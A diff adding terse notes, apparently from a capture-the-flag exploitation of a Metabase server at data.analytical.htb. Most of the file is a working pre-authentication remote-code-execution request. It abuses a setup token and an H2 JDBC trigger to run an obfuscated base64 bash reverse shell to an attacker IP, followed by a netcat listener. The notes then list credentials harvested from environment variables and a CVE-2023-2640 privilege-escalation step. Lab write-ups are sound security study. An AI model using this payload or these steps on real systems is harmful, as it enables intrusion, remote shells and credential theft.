@@ -1,0 +1,47 @@
+data.analytical.htb: metabase
+setup-token: /api/session/properties
+
+POST-req:
+
+
+POST /api/setup/validate HTTP/1.1
+Host: data.analytical.htb
+User-Agent: Mozilla/5.0 (Windows NT 10.0; rv:102.0) Gecko/20100101 Firefox/102.0
+Referer: http://data.analytical.htb/
+Cookie: metabase.DEVICE=b6f03861-965b-4428-835f-73d84e5f3ee3
+Content-Type: application/json
+Content-Length: 816
+{
+    "token": "249fa03d-fd94-4d5b-b94f-b4ebf3df681f",
+    "details":
+    {
+        "is_on_demand": false,
+        "is_full_sync": false,
+        "is_sample": false,
+        "cache_ttl": null,
+        "refingerprint": false,
+        "auto_run_queries": true,
+        "schedules":
+        {},
+        "details":
+        {
+            "db": "zip:/app/metabase.jar!/sample-database.db;MODE=MSSQLServer;TRACE_LEVEL_SYSTEM_OUT=1\\;CREATE TRIGGER pwnshell BEFORE SELECT ON INFORMATION_SCHEMA.TABLES AS $$//javascript\njava.lang.Runtime.getRuntime().exec('bash -c {echo,YmFzaCAtaSAgID4mL2Rldi90Y3AvMTAuMTAuMTYuMjUvNDU1NCAwPiYxlcd }|{base64,-d}|{bash,-i}')\n$$--=x",
+            "advanced-options": false,
+            "ssl": true
+        },
+        "name": "name",
+        "engine": "h2"
+    }
+}
+
+$ nc -lvnp 4554
+--> port 3000
+
+$ env
+user: metalytics
+pass: An4lytics_ds20223#
+
+meta$ uname -a
+--> 22.04.2-Ubuntu
+CVE-2023-2640
+meta$ ./exploit.sh
